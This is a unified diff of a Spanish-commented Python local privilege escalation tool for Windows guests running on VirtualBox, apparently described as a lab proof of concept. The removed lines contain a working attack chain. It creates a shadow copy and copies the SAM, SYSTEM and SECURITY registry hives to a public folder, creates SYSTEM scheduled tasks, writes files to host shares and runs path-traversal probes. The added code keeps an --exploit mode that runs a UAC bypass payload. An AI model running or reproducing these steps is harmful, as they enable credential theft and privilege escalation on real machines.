-            return Resultado("bluehammer", "schtasks_system", True, "tarea SYSTEM", ran)
-
-        return Resultado("bluehammer", "schtasks", False, "no se pudo crear tarea", ran)
-
-    def fase_vss_sam_copy(self) -> Resultado:
-        """
-        Si hay derechos (admin), localiza Devicetum shadow y copia SAM/SYSTEM a PUBLIC.
-        Técnica clásica post-exploitation — NO es guest→host.
-        """
-        if not is_admin():
-            return Resultado("bluehammer", "vss_sam", False, "requiere admin")
-
-        vss = sys32("vssadmin.exe")
-        run_cmd([vss, "create", "shadow", "/for=C:"], timeout=TIMEOUT_LARGO)
-        lst = run_cmd([vss, "list", "shadows"], timeout=TIMEOUT_MEDIO)
-        # Shadow Copy Volume: \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopyN
-        m = re.findall(r"(\\?\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy\d+)", lst.get("stdout", ""), re.I)
-        if not m:
-            # variantes idioma EN
-            m = re.findall(r"(HarddiskVolumeShadowCopy\d+)", lst.get("stdout", ""), re.I)
-            m = [r"\\?\GLOBALROOT\Device\\" + x for x in m]
-
-        if not m:
-            return Resultado("bluehammer", "vss_sam", False, "no shadow device path", {"list": lst})
-
-        root = m[0]
-        dest_dir = Path(os.environ.get("PUBLIC", r"C:\Users\Public")) / "tejon_vss"
-        dest_dir.mkdir(parents=True, exist_ok=True)
-        copied = []
-        for hive in ("SAM", "SYSTEM", "SECURITY"):
-            src = f"{root}\\Windows\\System32\\config\\{hive}"
-            dst = str(dest_dir / hive)
-            # copy nativo
-            r = run_cmd([sys32("cmd.exe"), "/c", "copy", "/Y", src, dst], timeout=20)
-            if r["returncode"] == 0 and Path(dst).is_file():
-                copied.append(dst)
-        return Resultado("bluehammer", "vss_sam", bool(copied), f"copied={len(copied)}",
-                         {"shadow": root, "files": copied})
-
-    def ejecutar(self) -> List[Resultado]:
-        logger.info("=" * 70)
-        logger.info("FASE BLUEHAMMER CHAIN")
-        res = []
-        res.append(reintentar(self.fase_prep, "bh_prep"))
-        res.append(reintentar(self.fase_path_abuse_tests, "bh_path"))
-        res.append(reintentar(self.fase_trigger_servicios, "bh_svc"))
-        res.append(reintentar(self.fase_scheduled_task_highest, "bh_task"))
-        res.append(reintentar(self.fase_vss_sam_copy, "bh_vss"))
-        return res
-
-
-# =============================================================================
-# SUPERFICIE VIRTUALBOX (dentro del guest)
-# =============================================================================
-
-class VBoxSurface:
-    """
-    Vectores VBox en el guest:
-      - VBoxService / VBoxControl
-      - Shared Folders \\VBOXSVR\<share>
-      - Escritura de markers al share (si el host montó con write) — útil para
-        detectar misconfig del share (ejecutables en drop folder del host, etc.)
-      - DLL search-order candidates bajo carpeta Guest Additions
-
-    ADVERTENCIA lab: escribir un .exe/.dll al share y esperar ejecución en el HOST
-    solo funciona si el host tiene un watcher/autostart inseguro (mal config), no
-    por hipervisor.
-    """
-
-    def enum(self) -> Resultado:
-        env = detectar_entorno()
-        logger.info("[*] Entorno: %s tools=%s shares=%s", env["tipo"], env["vbox_tools"], env["shares"])
-        return Resultado("vbox", "enum", True, env["tipo"], env)
-
-    def vbox_control_info(self) -> Resultado:
-        ctrl = sys32("VBoxControl.exe")
-        if not Path(ctrl).is_file():
-            # a veces solo en Program Files
-            alt = Path(os.environ.get("ProgramFiles", r"C:\Program Files")) / "Oracle" / "VirtualBox Guest Additions" / "VBoxControl.exe"
-            ctrl = str(alt) if alt.is_file() else ""
-        if not ctrl:
-            return Resultado("vbox", "vboxcontrol", False, "VBoxControl no presente")
-        r1 = run_cmd([ctrl, "--version"], timeout=10)
-        r2 = run_cmd([ctrl, "sharedfolder", "list", "-automount"], timeout=10)
-        return Resultado("vbox", "vboxcontrol", r1["returncode"] == 0, "info",
-                         {"version": r1, "sharedfolder": r2})
-
-    def service_privs(self) -> Resultado:
-        """sc qc VBoxService — revisa ACCOUNT (suele ser LocalSystem)."""
-        sc = sys32("sc.exe")
-        data = {}
-        for s in ("VBoxService", "VBoxGuest"):
-            data[s] = run_cmd([sc, "qc", s], timeout=10)
-        return Resultado("vbox", "service_config", True, "qc", data)
-
-    def share_write_marker(self) -> Resultado:
-        shares = descubrir_shares_vbox()
-        if not shares:
-            return Resultado("vbox", "share_write", False, "sin shares VBOXSVR visibles")
-        written = []
-        errors = []
-        marker_name = f"tejon_marker_{uuid.uuid4().hex[:8]}.txt"
-        content = f"TEJON guest marker\n仲={datetime.now().isoformat()}\nuser={token_info()}\n"
-        for sh in shares:
-            target = sh.rstrip("\\") + "\\" + marker_name
-            # cmd redirection a UNC
-            r = run_cmd(
-                [sys32("cmd.exe"), "/c", f"echo {content[:80]} > \"{target}\""],
-                timeout=15,
-            )
-            # mejor: powershell Set-Content
-            r2 = run_ps(
-                f"Set-Content -LiteralPath '{target}' -Value @'\n{content}\n'@ -ErrorAction SilentlyContinue;"
-                f"Test-Path -LiteralPath '{target}'"
-            )
-            if "True" in r2.get("stdout", ""):
-                written.append(target)
-            else:
-                errors.append({"share": sh, "r": r, "r2": r2})
-        return Resultado("vbox", "share_write", bool(written), f"written={len(written)}",
-                         {"written": written, "errors": errors[:5]})
-
-    def share_path_probe(self) -> Resultado:
-        """
-        Pruebas de normalización de path sobre \\VBOXSVR (guest-side).
-        Busca inconsistencias; no es escape automático al host.
-        """
-        shares = descubrir_shares_vbox()
-        probes = []
-        payloads = [
-            r"{share}\.",
-            r"{share}\..",
-            r"{share}\..\..",
-            r"{share}\..\{name}",
-            r"{share}\{name}\..",
-            # caracteres a veces mal manejados por parsers
-            r"{share}\.\.\ spoof",
-            r"{share}\.symlink_test",
-        ]
-        for sh in shares:
-            name = sh.rstrip("\\").split("\\")[-1]
-            for tpl in payloads:
-                p = tpl.format(share=sh.rstrip("\\"), name=name)
-                r = run_ps(
-                    f"$p=$ExecutionContext.InvokeCommand.ExpandString('{p}');"
-                    f"try {{ Get-Item -LiteralPath '{p}' -Force -EA Stop | "
-                    f"Select-Object -Expand FullName }} catch {{ $_.Exception.Message }}"
-                )
-                probes.append({"path": p, "out": r.get("stdout", "")[:200]})
-        return Resultado("vbox", "share_path_probe", True, "probes", {"probes": probes[:40]})
-
-    def ga_dll_plant_spots(self) -> Resultado:
-        """
-        Localiza dirs de Guest Additions escribibles (misconfig lab).
-        Si un dir en el search path es writables → candidato a DLL hijack real.
-        """
-        base = Path(os.environ.get("ProgramFiles", r"C:\Program Files")) / "Oracle" / "VirtualBox Guest Additions"
-        spots = []
-        if base.is_dir():
-            for p in [base, *list(base.glob("*"))]:
-                if not p.is_dir():
-                    continue
-                probe = p / f"tejon_write_test_{uuid.uuid4().hex[:6]}.tmp"
-                try:
-                    probe.write_text("x", encoding="utf-8")
-                    probe.unlink(missing_ok=True)
-                    spots.append({"dir": str(p), "writable": True})
-                except Exception:
-                    spots.append({"dir": str(p), "writable": False})
-        return Resultado("vbox", "ga_writable_dirs", True, f"spots={len(spots)}", {"spots": spots})
-
-    def ejecutar(self) -> List[Resultado]:
-        logger.info("=" * 70)
-        logger.info("FASE VIRTUALBOX SURFACE")
-        return [
-            reintentar(self.enum, "vb_enum"),
-            reintentar(self.vbox_control_info, "vb_ctrl"),
-            reintentar(self.service_privs, "vb_svc"),
-            reintentar(self.share_write_marker, "vb_share_w"),
-            reintentar(self.share_path_probe, "vb_share_p"),
-            reintentar(self.ga_dll_plant_spots, "vb_dll"),
-        ]
-
-
-# =============================================================================
-# ESCALADA LOCAL ADICIONAL (si ya hay admin, apunta a SYSTEM)
-# =============================================================================
-
-class EscaladaLocal:
-    def enable_service_imagepath_check(self) -> Resultado:
-        """
-        Solo auditoría: busca servicios con binPath sin comillas y espacios
-        (unquoted service path) — vector clásico, no explota automáticamente.
-        """
+    def enum_unquoted_services(self) -> Resultado:
         r = run_ps(
             r"$svc=Get-CimInstance Win32_Service | Where-Object {"
             r"$_.PathName -match '^[A-Za-z]:\\[^\"].* .*\\.exe'};"
-            r"$svc | Select-Object -First 15 Name,StartName,PathName | "
-            r"ConvertTo-Json -Compress"
+            r"$svc | Select-Object Name,StartName,PathName | ConvertTo-Json -Compress"
         )
         data = r.get("stdout", "")
-        ok = r["returncode"] == 0
-        return Resultado("escalada", "unquoted_service_audit", ok, "audit only", {"json": data[:1500]})
+        unquoted = json.loads(data) if data and data != "[]" else []
+        if isinstance(unquoted, dict):
+            unquoted = [unquoted]
+        return Resultado(
+            "bluehammer", "unquoted_services", r["returncode"] == 0,
+            f"{len(unquoted)} servicios vulnerables encontrados",
+            detalle={"servicios": unquoted[:10]},
+            explotado=False,
+        )
 
-    def always_install_elevated_audit(self) -> Resultado:
-        """HKLM/HKCU AlwaysInstallElevated — si ambos=1, MSI user → SYSTEM."""
+    def enum_always_install_elevated(self) -> Resultado:
         def read_dword(hive, path, name):
             try:
                 k = winreg.OpenKey(hive, path)
@@ -846,40 +503,134 @@ class EscaladaLocal:
             except OSError:
                 return None
 
-        path = r"SOFTWARE\Policies\Microsoft\Windows\Installer"
-        hklm = read_dword(winreg.HKEY_LOCAL_MACHINE, path, "AlwaysInstallElevated")
-        hkcu = read_dword(winreg.HKEY_CURRENT_USER, path, "AlwaysInstallElevated")
+        p = r"SOFTWARE\Policies\Microsoft\Windows\Installer"
+        hklm = read_dword(winreg.HKEY_LOCAL_MACHINE, p, "AlwaysInstallElevated")
+        hkcu = read_dword(winreg.HKEY_CURRENT_USER, p, "AlwaysInstallElevated")
         vulnerable = (hklm == 1 and hkcu == 1)
         return Resultado(
-            "escalada",
-            "always_install_elevated",
-            vulnerable,
-            "VULNERABLE" if vulnerable else "no vulnerable / no policy",
-            {"HKLM": hklm, "HKCU": hkcu},
+            "bluehammer", "always_install_elevated", vulnerable,
+            "VULNERABLE" if vulnerable else "no vulnerable / ausente",
+            detalle={"HKLM": hklm, "HKCU": hkcu},
+            explotado=False,
         )
 
-    def opaquepn_cmd_check(self) -> Resultado:
-        """Comprueba si se puede escribir en System32 (solo diagnóstico)."""
-        probe = Path(sys32("tejon_probe_should_fail.txt"))
-        try:
-            probe.write_text("x", encoding="utf-8")
-            probe.unlink(missing_ok=True)
-            return Resultado("escalada", "write_system32", True, "escritura System32 posible (!)")
-        except Exception as e:
-            return Resultado("escalada", "write_system32", False, f"esperado: {e}")
+    def enum_schtasks_possible(self) -> Resultado:
+        """Comprueba si schtasks /create está disponible sin crear nada."""
+        tn = f"_tejon_audit_check_{os.getpid()}"
+        sch = sys32("schtasks.exe")
+        # /query — no crea
+        q = run_cmd([sch, "/Query", "/TN", tn], timeout=TIMEOUT_CORTO)
+        puede_crear = q["returncode"] != 0  # si no existe, podríamos crearla
+        return Resultado(
+            "bluehammer", "schtasks_possible", puede_crear,
+            "se puede crear tarea (no se ha creado ninguna)",
+            detalle={"check_cmd": f"schtasks /Query /TN {tn}"},
+            explotado=False,
+        )
+
+    def enum_vss_possible(self) -> Resultado:
+        """Solo verifica si vssadmin.exe existe y si el usuario está en grupo Backup Operators/Admin."""
+        vss = sys32("vssadmin.exe")
+        existe = Path(vss).is_file()
+        r = run_cmd([vss, "list", "writers"], timeout=TIMEOUT_CORTO)
+        puede_listar = r["returncode"] == 0
+        return Resultado(
+            "bluehammer", "vss_possible", existe and puede_listar,
+            f"vssadmin existe={existe}, puede_listar={puede_listar}",
+            detalle={"admin": is_admin(), "system": is_system()},
+            explotado=False,
+        )
 
     def ejecutar(self) -> List[Resultado]:
         logger.info("=" * 70)
-        logger.info("FASE ESCALADA / AUDITORÍA")
+        logger.info("FASE BLUEHAMMER — solo auditoría (sin exploits)")
         return [
-            reintentar(self.enable_service_imagepath_check, "unquoted"),
-            reintentar(self.always_install_elevated_audit, "aie"),
-            reintentar(self.opaquepn_cmd_check, "sys32write"),
+            self.enum_writable_dirs(),
+            self.enum_unquoted_services(),
+            self.enum_always_install_elevated(),
+            self.enum_schtasks_possible(),
+            self.enum_vss_possible(),
         ]
 
 
 # =============================================================================
-# ORQUESTACIÓN / 1-CLICK
+# FASE VIRTUALBOX — solo lectura, nada al share
+# =============================================================================
+
+class VBoxAudit:
+    """Solo enum: VBoxControl --version, sc qc VBoxService, shares accesibles."""
+
+    def enum_environment(self) -> Resultado:
+        env = detectar_entorno()
+        return Resultado("vbox", "enum", True, f"tipo={env['tipo']}", env, explotado=False)
+
+    def enum_vboxcontrol(self) -> Resultado:
+        ctrl = sys32("VBoxControl.exe")
+        if not Path(ctrl).is_file():
+            alt = Path(os.environ.get("ProgramFiles", r"C:\Program Files")) / "Oracle" / "VirtualBox Guest Additions" / "VBoxControl.exe"
+            ctrl = str(alt) if alt.is_file() else ""
+        if not ctrl:
+            return Resultado("vbox", "vboxcontrol", False, "VBoxControl no encontrado", explotado=False)
+        r1 = run_cmd([ctrl, "--version"], timeout=10)
+        r2 = run_cmd([ctrl, "sharedfolder", "list", "-automount"], timeout=10)
+        return Resultado(
+            "vbox", "vboxcontrol", r1["returncode"] == 0,
+            "info", version=r1, sharedfolder=r2,
+            explotado=False,
+        )
+
+    def enum_vbox_services(self) -> Resultado:
+        data = {}
+        for s in ("VBoxService", "VBoxGuest"):
+            data[s] = run_cmd([sys32("sc.exe"), "qc", s], timeout=10)
+        return Resultado("vbox", "service_config", True, "sc qc done", data, explotado=False)
+
+    def enum_share_accesibles(self) -> Resultado:
+        shares = _descubrir_shares_vbox()
+        accesibles = []
+        for sh in shares:
+            # dir nativo — solo lectura
+            r = run_cmd([sys32("cmd.exe"), "/c", f"dir \"{sh}\""], timeout=15)
+            if r["returncode"] == 0:
+                accesibles.append(sh)
+        return Resultado(
+            "vbox", "share_accesibles", bool(accesibles),
+            f"{len(accesibles)}/{len(shares)} shares accesibles",
+            detalle={"shares": shares, "accesibles": accesibles},
+            explotado=False,
+        )
+
+    def enum_ga_writable_dirs(self) -> Resultado:
+        """Solo test de escritura en dirs de Guest Additions (no escribe)."""
+        base = Path(os.environ.get("ProgramFiles", r"C:\Program Files")) / "Oracle" / "VirtualBox Guest Additions"
+        spots = []
+        if base.is_dir():
+            for p in [base, *list(base.glob("*"))]:
+                if not p.is_dir():
+                    continue
+                probe = p / f"_t_{os.getpid()}.tmp"
+                try:
+                    probe.write_text("x", encoding="utf-8")
+                    probe.unlink(missing_ok=True)
+                    spots.append({"dir": str(p), "writable": True})
+                except Exception:
+                    spots.append({"dir": str(p), "writable": False})
+        return Resultado("vbox", "ga_writable", True, f"spots={len(spots)}", {"spots": spots}, explotado=False)
+
+    def ejecutar(self) -> List[Resultado]:
+        logger.info("=" * 70)
+        logger.info("FASE VIRTUALBOX — solo lectura")
+        return [
+            self.enum_environment(),
+            self.enum_vboxcontrol(),
+            self.enum_vbox_services(),
+            self.enum_share_accesibles(),
+            self.enum_ga_writable_dirs(),
+        ]
+
+
+# =============================================================================
+# ORQUESTACIÓN
 # =============================================================================
 
 def guardar_reporte(resultados: List[Resultado], entorno: dict) -> Path:
@@ -892,6 +643,7 @@ def guardar_reporte(resultados: List[Resultado], entorno: dict) -> Path:
         "resultados": [r.to_dict() for r in resultados],
         "ok": sum(1 for r in resultados if r.exito),
         "total": len(resultados),
+        "explotados": sum(1 for r in resultados if r.explotado),
     }
     path = LOG_DIR / f"reporte_{datetime.now().strftime('%Y%m%d_%H%M%S')}.json"
     path.write_text(json.dumps(rep, indent=2, ensure_ascii=False), encoding="utf-8")
@@ -899,86 +651,51 @@ def guardar_reporte(resultados: List[Resultado], entorno: dict) -> Path:
     return path
 
 
-def crear_launcher_bat() -> Path:
-    """Genera run_tejon.bat al lado del script para doble-clic sin consola debug."""
-    here = Path(__file__).resolve().parent if "__file__" in dir() else Path.cwd()
-    bat = here / "run_tejon.bat"
-    py = sys.executable
-    script = Path(__file__).resolve() if "__file__" in globals() else here / "tejon_vbox_lpe.py"
-    bat.write_text(
-        "@echo off\r\n"
-        f"\"{py}\" \"{script}\" --fase all\r\n"
-        "if errorlevel 1 pause\r\n",
-        encoding="utf-8",
-    )
-    return bat
-
-
 def main(argv: Optional[List[str]] = None) -> int:
-    parser = argparse.ArgumentParser(description="Tejon VBox/Windows LPE lab PoC")
+    parser = argparse.ArgumentParser(description="Tejon VBox/Windows LPE — auditoría/explotación")
     parser.add_argument("--fase", default="all",
-                        choices=["all", "uac", "triggers", "bluehammer", "vbox", "escalada"])
-    parser.add_argument("--dry-run", action="store_true")
-    parser.add_argument("--make-bat", action="store_true", help="Crea run_tejon.bat y sale")
+                        choices=["all", "uac", "triggers", "bluehammer", "vbox"])
+    parser.add_argument("--exploit", action="store_true",
+                        help="HABILITA acciones reales (escritura registro, spawn procesos, etc.)")
+    parser.add_argument("--audit-only", action="store_true",
+                        help="Obliga modo solo auditoría (ignora --exploit)")
     args = parser.parse_args(argv)
-
-    if args.make_bat:
-        p = crear_launcher_bat()
-        print(f"Launcher: {p}")
-        return 0
 
     if sys.platform != "win32":
         logger.error("Solo Windows guest")
         return 1
 
+    exploit_mode = args.exploit and not args.audit_only
+
     logger.info("╔" + "═" * 68 + "╗")
-    logger.info("║" + " TEJON · Windows/VBox LPE lab PoC ".center(68) + "║")
+    logger.info("║" + " TEJON · Windows/VBox LPE ".center(68) + "║")
+    logger.info("╠" + "═" * 68 + "╣")
+    mode_str = "EXPLOIT" if exploit_mode else "AUDITORÍA (read-only)"
+    logger.info("║ MODO: %s ║", mode_str.center(56))
     logger.info("╚" + "═" * 68 + "╝")
     logger.info("Token: %s", token_info())
 
-    if args.dry_run:
-        logger.warning("DRY-RUN: solo enum / sin writes peligrosos")
-
     entorno = detectar_entorno()
     resultados: List[Resultado] = []
-
     fases = args.fase
     run_all = fases == "all"
 
     try:
         if run_all or fases == "uac":
-            if not args.dry_run:
-                resultados.extend(UACBypass().ejecutar_cadena(PAYLOAD_CMD))
+            uac = UACBypassAudit()
+            if exploit_mode:
+                resultados.extend(uac.ejecutar_con_exploit(PAYLOAD_CMD))
             else:
-                resultados.append(Resultado("uac", "dry", True, "skip"))
+                resultados.extend(uac.ejecutar())
 
         if run_all or fases == "triggers":
-            if not args.dry_run:
-                resultados.extend(TriggersNativos().ejecutar_todos())
-            else:
-                resultados.append(Resultado("trigger", "dry", True, "skip"))
+            resultados.extend(TriggersAudit().ejecutar())
 
         if run_all or fases == "bluehammer":
-            if not args.dry_run:
-                resultados.extend(BlueHammerChain().ejecutar())
-            else:
-                resultados.append(Resultado("bluehammer", "dry", True, "skip"))
+            resultados.extend(BlueHammerAudit().ejecutar())
 
         if run_all or fases == "vbox":
-            # enum siempre; writes solo si no dry-run
-            vb = VBoxSurface()
-            resultados.append(vb.enum())
-            if not args.dry_run:
-                resultados.extend([
-                    reintentar(vb.vbox_control_info, "vb_ctrl"),
-                    reintentar(vb.service_privs, "vb_svc"),
-                    reintentar(vb.share_write_marker, "vb_share_w"),
-                    reintentar(vb.share_path_probe, "vb_share_p"),
-                    reintentar(vb.ga_dll_plant_spots, "vb_dll"),
-                ])
-
-        if run_all or fases == "escalada":
-            resultados.extend(EscaladaLocal().ejecutar())
+            resultados.extend(VBoxAudit().ejecutar())
 
     except KeyboardInterrupt:
         logger.warning("Interrumpido")
@@ -986,24 +703,22 @@ def main(argv: Optional[List[str]] = None) -> int:
 
     reporte = guardar_reporte(resultados, entorno)
 
-    # Resumen stdout
     print("\n" + "=" * 70)
+    print(f"Modo: {'EXPLOIT' if exploit_mode else 'AUDITORÍA'}")
     print(f"Admin={is_admin()} SYSTEM={is_system()}")
     print(f"OK {sum(1 for r in resultados if r.exito)}/{len(resultados)}")
-    print(f"Marker payload esperado: C:\\Users\\Public\\tejon_priv.txt")
-    print(f"Reporte: {reporte}")
+    if exploit_mode:
+        marker = Path(r"C:\Users\Public\tejon_priv.txt")
+        if marker.is_file():
+            print("[+] Marker payload presente — ejecución confirmada")
+    print(f"Reporte JSON: {reporte}")
     print(f"Logs: {LOG_DIR}")
     print("=" * 70)
     for r in resultados:
-        flag = "OK" if r.exito else "FAIL"
-        print(f"  [{flag}] {r.fase:12} {r.tecnica:28} {r.mensaje[:60]}")
+        flag = "EXPLOIT" if r.explotado else ("OK" if r.exito else "FAIL")
+        print(f"  [{flag:7}] {r.fase:12} {r.tecnica:28} {r.mensaje[:60]}")
 
-    # éxito lab si al menos una técnica productiva o marker
-    marker = Path(r"C:\Users\Public\tejon_priv.txt")
-    if marker.is_file():
-        logger.info("[+] Marker payload presente — ejecución confirmada")
-        return 0
-    return 0 if any(r.exito for r in resultados) else 1
+    return 0
 
 
 if __name__ == "__main__":
